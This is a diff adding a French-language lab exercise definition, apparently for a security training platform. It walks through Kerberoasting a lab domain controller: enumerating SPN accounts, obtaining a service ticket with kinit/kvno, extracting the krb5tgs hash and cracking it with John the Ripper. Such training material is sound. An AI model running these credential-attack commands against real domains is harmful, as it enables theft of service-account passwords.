@@ -1,0 +1,41 @@
+{
+  "3": {
+    "title": "Kerberoasting — extraire et casser un ticket de service",
+    "environment": "Kali Linux (terminal Nyx Shell) — cible : lab ad-001 (10.10.0.10)",
+    "targets": [
+      {
+        "name": "dc01",
+        "image": "nyx/lab-ad-corp",
+        "ip": "10.10.0.10",
+        "hostname": "dc01.corp.lab"
+      }
+    ],
+    "objectives": [
+      "Énumérer les comptes de service disposant d’un SPN",
+      "Obtenir un ticket TGS pour un compte Kerberoastable et en extraire le hash",
+      "Casser le hash extrait hors ligne avec une wordlist"
+    ],
+    "steps": [
+      {
+        "title": "Énumérer les comptes avec SPN",
+        "description": "Liste les comptes de service disposant d’un Service Principal Name.",
+        "code": "GetUserSPNs.py corp.lab/utilisateur:motdepasse -dc-ip 10.10.0.10"
+      },
+      {
+        "title": "Obtenir un ticket de service",
+        "description": "Certaines cibles (notamment les contrôleurs de domaine Samba) rejettent la demande automatique `-request` d’impacket pour une raison d’interopérabilité Kerberos — obtiens le ticket via les outils Kerberos standards à la place.",
+        "code": "kinit utilisateur@CORP.LAB && kvno HTTP/svc-web.corp.lab"
+      },
+      {
+        "title": "Extraire le hash Kerberoastable",
+        "description": "Décrit le contenu du ticket obtenu et en extrait le hash au format krb5tgs, cassable par John/Hashcat.",
+        "code": "describeTicket.py /tmp/krb5cc_0"
+      },
+      {
+        "title": "Casser le hash hors ligne",
+        "description": "Utilise John the Ripper ou Hashcat avec une wordlist pour retrouver le mot de passe en clair.",
+        "code": "john --wordlist=/usr/share/wordlists/rockyou.txt --format=krb5tgs hash.txt"
+      }
+    ]
+  }
+}
